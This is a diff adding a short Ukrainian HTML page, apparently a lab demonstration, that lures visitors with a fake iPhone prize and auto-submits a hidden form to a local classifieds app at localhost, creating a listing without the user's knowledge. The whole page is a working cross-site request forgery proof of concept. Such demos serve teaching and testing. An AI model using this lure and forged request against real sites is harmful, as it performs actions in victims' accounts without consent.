@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html lang="uk">
+
+<head>
+    <meta charset="UTF-8">
+    <title>Виграй iPhone!</title>
+</head>
+
+<body>
+
+    <h1>Вітаємо! Ви виграли iPhone</h1>
+    <p>Зачекайте, сторінка завантажується…</p>
+
+    <form id="attack" method="post" action="http://localhost:8000/add.php">
+        <input type="hidden" name="title" value="CSRF-атака: оголошення без відома автора">
+        <input type="hidden" name="description" value="Це оголошення створила стороння сторінка.">
+        <input type="hidden" name="price" value="1">
+        <input type="hidden" name="category" value="Книги">
+    </form>
+
+    <script>
+        document.getElementById('attack').submit();
+    </script>
+
+</body>
+
+</html>
